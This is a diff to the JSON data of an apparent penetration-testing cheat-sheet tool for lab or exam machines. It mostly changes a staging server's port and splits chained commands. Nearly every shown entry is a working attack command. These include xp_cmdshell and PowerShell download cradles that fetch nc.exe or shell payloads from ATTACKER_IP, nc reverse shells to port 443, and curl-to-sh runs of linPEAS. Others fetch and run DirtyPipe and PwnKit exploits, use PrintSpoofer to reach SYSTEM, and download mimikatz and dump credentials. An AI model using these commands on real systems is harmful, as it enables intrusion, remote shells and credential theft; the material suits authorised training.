@@ -184,7 +184,7 @@
     "explanation": "Linux root proof: flag, user, hostname and interface addresses in one frame"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "Windows administrator proof: the same four elements chained so they land in one screenshot"
    }
   ],
@@ -5444,8 +5444,8 @@
     "explanation": "1a. Manual enable, for a client without the helper (sqsh, a web SQLi, a GUI). Then EXEC xp_cmdshell 'whoami'"
    },
    {
-    "cmd": "EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP/nc.exe -o C:\\Windows\\Temp\\nc.exe\"';",
-    "explanation": "1b. Pull nc.exe from your ~/evil server (cd ~/evil && sudo python3 -m http.server 80). Listener up first: nc -lvnp 443"
+    "cmd": "EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -o C:\\Windows\\Temp\\nc.exe\"';",
+    "explanation": "1b. Pull nc.exe from your ~/evil server (cd ~/evil && python3 -m http.server 8081). Listener up first: nc -lvnp 443"
    },
    {
     "cmd": "EXEC xp_cmdshell 'C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe';",
@@ -7888,7 +7888,7 @@
   "description": "If the app fetches URLs (image URL, webhook, PDF generator), try pointing it at internal services or your listener. Can access localhost services invisible from outside.",
   "commands": [
    {
-    "cmd": "curl 'http://$IP/fetch?url=http://ATTACKER_IP/'",
+    "cmd": "curl 'http://$IP/fetch?url=http://ATTACKER_IP:8081/'",
     "explanation": "Confirm first: point it at yourself. A request in your own HTTP log proves the target fetches what you tell it, before you guess at internal ports"
    },
    {
@@ -8502,7 +8502,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "'; EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP/shell.exe -OutFile C:\\Windows\\Temp\\s.exe\"';-- -",
+    "cmd": "'; EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP:8081/shell.exe -OutFile C:\\Windows\\Temp\\s.exe\"';-- -",
     "explanation": "Download reverse shell via xp_cmdshell",
     "note": "Download-and-run, once xp_cmdshell works. Set up your listener first and remember the target writes to C:\\\\Windows\\\\Temp, which you may need to clean up for the report."
    },
@@ -11674,8 +11674,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "cp /usr/share/powershell-empire/empire/server/data/module_source/management/powercat.ps1 . && sudo python3 -m http.server 80",
-    "explanation": "Kali's copy of powercat, served from the current directory. Then on the target: powershell -c \"irm http://<KALI_IP>/powercat.ps1 | iex; powercat -c <KALI_IP> -p 443 -e cmd.exe\" - in memory, nothing on disk"
+    "cmd": "cp /usr/share/powershell-empire/empire/server/data/module_source/management/powercat.ps1 . && python3 -m http.server 8081",
+    "explanation": "Kali's copy of powercat, served from the current directory. Then on the target: powershell -c \"irm http://<KALI_IP>:8081/powercat.ps1 | iex; powercat -c <KALI_IP> -p 443 -e cmd.exe\" - in memory, nothing on disk"
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -12024,7 +12024,7 @@
   "description": "If the target simulates a user opening files (phishing scenario), craft a malicious document or HTA.",
   "commands": [
    {
-    "cmd": "python3 -c \"import base64; cmd='powershell -nop -c \\\"IEX(New-Object Net.WebClient).DownloadString(\\'http://ATTACKER_IP/shell.ps1\\')\\\"'; print(base64.b64encode(cmd.encode('utf-16-le')).decode())\"",
+    "cmd": "python3 -c \"import base64; cmd='powershell -nop -c \\\"IEX(New-Object Net.WebClient).DownloadString(\\'http://ATTACKER_IP:8081/shell.ps1\\')\\\"'; print(base64.b64encode(cmd.encode('utf-16-le')).decode())\"",
     "explanation": "Build the UTF-16LE base64 blob first. powershell -e requires UTF-16LE, which is what the -16-le encoding here produces"
    },
    {
@@ -12141,7 +12141,7 @@
     "explanation": "History and config files - database and app passwords are often reused for root or other users"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/linpeas.sh -O /tmp/lp.sh && sh /tmp/lp.sh | tee /tmp/linpeas-output.txt",
+    "cmd": "wget http://ATTACKER_IP:8081/linpeas.sh -O /tmp/lp.sh && sh /tmp/lp.sh | tee /tmp/linpeas-output.txt",
     "section": "ESCALATE",
     "route": "User",
     "explanation": "Serve ~/evil first. Send the capture back and read it with peasread"
@@ -12580,13 +12580,13 @@
     "explanation": "Run this first. It answers the four questions that solve most Linux boxes - sudo rules, SUID binaries, capabilities, cron, loopback listeners, real shell users - in about five seconds, before any script has finished"
    },
    {
-    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
-    "explanation": "~/evil already holds linpeas.sh, winpeas.exe, nc.exe, mimikatz and the rest. Serve it; port 80 needs sudo",
+    "cmd": "cd ~/evil && python3 -m http.server 8081",
+    "explanation": "~/evil already holds linpeas.sh, winpeas.exe, nc.exe, mimikatz and the rest. Serve it on 8081 - no sudo needed",
     "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match.",
     "env": "kali"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tmp/linpeas-output.txt",
+    "cmd": "wget http://ATTACKER_IP:8081/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tmp/linpeas-output.txt",
     "explanation": "Fetch LinPEAS to /tmp, run it, and keep the output in a file. The saved copy is the point: LinPEAS prints far more than fits in a scrollback buffer"
    },
    {
@@ -12678,11 +12678,11 @@
     "explanation": "[KALI, in ~/evil] CHECK THESE FIRST lists the usual ways up with the next command, kernel CVEs last. Writes the clean text, JSON and HTML report beside the capture"
    },
    {
-    "cmd": "curl -s http://ATTACKER_IP/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
+    "cmd": "curl -s http://ATTACKER_IP:8081/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
     "explanation": "No wget on the target, or nothing may touch disk but the output: runs linPEAS straight from your server"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam",
+    "cmd": "wget http://ATTACKER_IP:8081/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam",
     "explanation": "Your own privesc enumeration beside linPEAS: confidence tiers and the GTFOBins payload per hit. Staged in ~/evil already"
    },
    {
@@ -13735,12 +13735,12 @@
     "env": "kali"
    },
    {
-    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
+    "cmd": "cd ~/evil && python3 -m http.server 8081",
     "explanation": "Serve the folder. Leave it running; the request log shows a 200 or a 404 for every fetch, which is how you tell a missing file from a blocked connection",
     "env": "kali"
    },
    {
-    "cmd": "uname -m; wget http://ATTACKER_IP/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
+    "cmd": "uname -m; wget http://ATTACKER_IP:8081/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
     "explanation": "On the target: x86_64 takes pspy64, i686 takes pspy32. Watches processes and file events every second; leave it running for a few minutes and keep working in another shell"
    }
   ],
@@ -13798,7 +13798,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "curl -s http://ATTACKER_IP/pspy64 -o /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
+    "cmd": "curl -s http://ATTACKER_IP:8081/pspy64 -o /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
     "explanation": "No wget on the target: the same fetch with curl"
    },
    {
@@ -13806,7 +13806,7 @@
     "explanation": "Only what root runs, for five minutes. A cron every minute or two shows up fast; anything calling a script or binary you can write is the finding"
    },
    {
-    "cmd": "cd /tmp && wget http://ATTACKER_IP/pspy32 -O pspy && chmod +x pspy && ./pspy -pf -i 1000",
+    "cmd": "cd /tmp && wget http://ATTACKER_IP:8081/pspy32 -O pspy && chmod +x pspy && ./pspy -pf -i 1000",
     "explanation": "The 32-bit build, for an i686 target where pspy64 says 'cannot execute binary file'"
    },
    {
@@ -14397,11 +14397,11 @@
     "explanation": "[KALI] DirtyPipe, CVE-2022-0847, kernels 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes. Copied from the local Exploit-DB and compiled into ~/evil. Compile on the target instead if its glibc is older. Build it on Kali first (searchsploit -m, gcc) and drop the binary in ~/evil, then serve ~/evil"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/dirtypipe -O /tmp/dp && chmod +x /tmp/dp && /tmp/dp /usr/bin/sudo",
+    "cmd": "wget http://ATTACKER_IP:8081/dirtypipe -O /tmp/dp && chmod +x /tmp/dp && /tmp/dp /usr/bin/sudo",
     "explanation": "Run it with any SUID-root binary as the argument; it hijacks that binary for a root shell. Build it on Kali first (searchsploit -m, gcc) and drop the binary in ~/evil, then serve ~/evil"
    },
    {
-    "cmd": "wget http://ATTACKER_IP/PwnKit -O /tmp/pwnkit && chmod +x /tmp/pwnkit && /tmp/pwnkit",
+    "cmd": "wget http://ATTACKER_IP:8081/PwnKit -O /tmp/pwnkit && chmod +x /tmp/pwnkit && /tmp/pwnkit",
     "explanation": "PwnKit, CVE-2021-4034: a bug in polkit's pkexec, not the kernel, so the kernel version says nothing. pkexec SUID and dated before January 2022 is the test. Build it on Kali first (searchsploit -m, gcc) and drop the binary in ~/evil, then serve ~/evil"
    },
    {
@@ -15094,6 +15094,16 @@
   "description": "First commands on any Windows foothold. Understand who you are, what the system is, what's running, and what network connections exist. This guides your entire privesc strategy.",
   "commands": [
    {
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
+    "explanation": "Find local.txt first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm",
+    "section": "FLAG"
+   },
+   {
+    "cmd": "cmd /c \"type <PATH> & whoami & hostname & ipconfig\"",
+    "explanation": "Type the path it printed: flag, user, host and IP in one screenshot. cmd /c so it runs from cmd and from evil-winrm",
+    "section": "FLAG"
+   },
+   {
     "cmd": "whoami /all",
     "explanation": "Who you are, your groups AND your privileges in one command. SeBackup → \"SeBackupPrivilege exploitation\", SeDebug → \"SeDebugPrivilege exploitation\", Backup Operators/DnsAdmins/Server Operators etc → \"Privileged group abuse\"",
     "section": "WHO",
@@ -15106,25 +15116,6 @@
     "accessNote": {
      "winrm": "often denied over WinRM (network logon) - the lines above give the version and build"
     }
-   },
-   {
-    "cmd": "cmd /c ver",
-    "explanation": "Windows version and build number - works over WinRM",
-    "section": "SYSTEM",
-    "fallback": true,
-    "useWhen": "systeminfo says Access denied - normal over WinRM (network logon)",
-    "preferOn": [
-     "winrm"
-    ]
-   },
-   {
-    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName",
-    "explanation": "Edition: Server 2019, Windows 10 Pro and so on",
-    "section": "SYSTEM",
-    "fallback": true,
-    "preferOn": [
-     "winrm"
-    ]
    }
   ],
   "links": [
@@ -15197,8 +15188,18 @@
   ],
   "alternatives": [
    {
-    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuild",
-    "explanation": "Build number - match it against kernel exploit and patch tables",
+    "cmd": "cmd /c ver",
+    "explanation": "Windows version and build number - works over WinRM",
+    "section": "SYSTEM",
+    "fallback": true,
+    "useWhen": "systeminfo says Access denied - normal over WinRM (network logon)",
+    "preferOn": [
+     "winrm"
+    ]
+   },
+   {
+    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName",
+    "explanation": "Edition: Server 2019, Windows 10 Pro and so on",
     "section": "SYSTEM",
     "fallback": true,
     "preferOn": [
@@ -15206,9 +15207,13 @@
     ]
    },
    {
-    "cmd": "wmic qfe list brief | findstr /i \"KB\"",
-    "explanation": "Installed hotfixes filtered to KB numbers - a quick patch-gap read",
-    "section": "SYSTEM"
+    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuild",
+    "explanation": "Build number - match it against kernel exploit and patch tables",
+    "section": "SYSTEM",
+    "fallback": true,
+    "preferOn": [
+     "winrm"
+    ]
    },
    {
     "cmd": "net user",
@@ -15239,7 +15244,7 @@
    },
    {
     "cmd": "netstat -ano",
-    "explanation": "Active connections and listeners with PIDs - a service on 127.0.0.1 only is a lead",
+    "explanation": "Anything LISTENING on 127.0.0.1 was invisible to your scan, often a privesc route; forward it with the Internal services card.",
     "section": "PROCESSES"
    },
    {
@@ -15351,12 +15356,6 @@
   "description": "Pick the access you have and the card shows only what to run at that level. Not sure? Pick that first.",
   "commands": [
    {
-    "cmd": "whoami /all",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "Mandatory Label: Medium = user (or admin held back by UAC), High = elevated admin, System = SYSTEM"
-   },
-   {
     "cmd": "whoami /priv | findstr /i \"SeImpersonate SeBackup SeDebug SeAssignPrimary\"",
     "section": "CHECK",
     "route": "Not sure",
@@ -15367,28 +15366,6 @@
     "section": "CHECK",
     "route": "Not sure",
     "explanation": "Your account listed here but Medium in whoami = admin under UAC: pick Admin"
-   },
-   {
-    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
-    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
-    "section": "FLAG",
-    "route": "Low-priv user"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
-    "shell": "ps"
    },
    {
     "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
@@ -15403,23 +15380,39 @@
     "route": "Low-priv user",
     "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
     "shell": "ps"
-   },
+   }
+  ],
+  "alternatives": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
     "section": "ESCALATE",
     "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card",
+    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read it with the winPEAS reading card",
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe; C:\\Windows\\Temp\\wp.exe quiet",
     "section": "ESCALATE",
     "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card",
+    "shell": "cmd",
+    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
+    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read it with the winPEAS reading card",
     "shell": "ps"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "shell": "ps",
+    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
+    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
     "section": "ESCALATE",
     "route": "Low-priv user",
     "fallback": true,
@@ -15428,13 +15421,45 @@
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe; iwr http://ATTACKER_IP/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe; C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "cmd",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "nc.exe, the payload the potato runs"
+   },
+   {
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "cmd",
+    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe",
     "section": "ESCALATE",
     "route": "Low-priv user",
     "fallback": true,
     "useWhen": "whoami /priv shows SeImpersonatePrivilege",
     "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
     "shell": "ps"
+   },
+   {
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "ps",
+    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
+    "explanation": "nc.exe, the payload the potato runs"
+   },
+   {
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "ps",
+    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
    },
    {
     "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
@@ -15453,20 +15478,6 @@
     "env": "kali"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Admin",
-    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Admin",
-    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
     "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
     "section": "DUMP",
     "route": "Admin",
@@ -15474,28 +15485,14 @@
     "env": "kali"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
     "section": "DUMP",
     "route": "SYSTEM",
     "explanation": "Pull mimikatz from your ~/evil server",
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
+    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
     "section": "DUMP",
     "route": "SYSTEM",
     "explanation": "Pull mimikatz from your ~/evil server",
@@ -15557,7 +15554,18 @@
   "seeAlso": [
    {
     "id": "v3-wpe-0",
-    "label": "Windows situational awareness - the full read"
+    "title": "Windows situational awareness",
+    "why": "whoami /all, local.txt, the full read"
+   },
+   {
+    "id": "v3-sa-39",
+    "title": "Token & privilege abuse (Potatoes)",
+    "why": "SeImpersonatePrivilege"
+   },
+   {
+    "id": "v3-sa-postwin-standalone",
+    "title": "Admin on this host — proof, dump, loot, spray",
+    "why": "admin or SYSTEM: proof, dump, spray"
    }
   ],
   "workflow": true,
@@ -15587,12 +15595,6 @@
   "objective": "Name the state you are in on this host - local user, domain user, local admin, or domain admin - and go to the card for that state.",
   "commands": [
    {
-    "cmd": "whoami /all",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "On the box. Mandatory Label: Medium = user (or admin held back by UAC), High = elevated admin, System = SYSTEM. Groups: BUILTIN\\Administrators = local admin, Domain Admins = domain admin"
-   },
-   {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
     "section": "CHECK",
     "route": "Not sure",
@@ -15614,28 +15616,6 @@
     "useWhen": "the domain login fails - it may be a local account",
     "explanation": "Same check as a local account. (Pwn3d!) here = local admin with a local account",
     "env": "kali"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
-    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
-    "section": "FLAG",
-    "route": "Low-priv user"
-   },
-   {
-    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
-    "shell": "ps"
    },
    {
     "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
@@ -15643,7 +15623,9 @@
     "route": "Low-priv user",
     "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
     "shell": "cmd"
-   },
+   }
+  ],
+  "alternatives": [
    {
     "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
     "section": "LOOT",
@@ -15652,35 +15634,35 @@
     "shell": "ps"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "A domain user can Kerberoast. Crack with hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt",
-    "env": "kali"
-   },
-   {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Map who can reach what before you grind privesc here - this user may already be admin somewhere else",
-    "env": "kali"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
     "section": "ESCALATE",
     "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card",
+    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read the output with the winPEAS reading card",
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe; C:\\Windows\\Temp\\wp.exe quiet",
     "section": "ESCALATE",
     "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card",
+    "shell": "cmd",
+    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
+    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "explanation": "Serve ~/evil first (cd ~/evil && python3 -m http.server 8081). Read the output with the winPEAS reading card",
     "shell": "ps"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "shell": "ps",
+    "cmd": "C:\\Windows\\Temp\\wp.exe quiet",
+    "explanation": "Run it - quiet keeps the banner and colour codes out of the output"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
     "section": "ESCALATE",
     "route": "Low-priv user",
     "fallback": true,
@@ -15689,13 +15671,45 @@
     "shell": "cmd"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe; iwr http://ATTACKER_IP/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe; C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "cmd",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "nc.exe, the payload the potato runs"
+   },
+   {
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "cmd",
+    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe",
     "section": "ESCALATE",
     "route": "Low-priv user",
     "fallback": true,
     "useWhen": "whoami /priv shows SeImpersonatePrivilege",
     "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
     "shell": "ps"
+   },
+   {
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "ps",
+    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
+    "explanation": "nc.exe, the payload the potato runs"
+   },
+   {
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "shell": "ps",
+    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "Run it with nc -lvnp 443 waiting on Kali"
    },
    {
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -15714,20 +15728,6 @@
     "env": "kali"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Local admin",
-    "explanation": "proof.txt from that shell, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Local admin",
-    "explanation": "proof.txt from that shell, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "section": "DUMP",
     "route": "Local admin",
@@ -15742,28 +15742,14 @@
     "env": "kali"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
